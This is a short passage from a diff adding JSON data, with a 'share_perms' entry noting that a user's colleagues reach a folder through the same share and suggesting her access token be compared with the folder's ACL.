+    "share_perms": "Her colleagues get in through the same share. Compare her token with the folder's ACL."
+   }
+  }
+ ]
+}
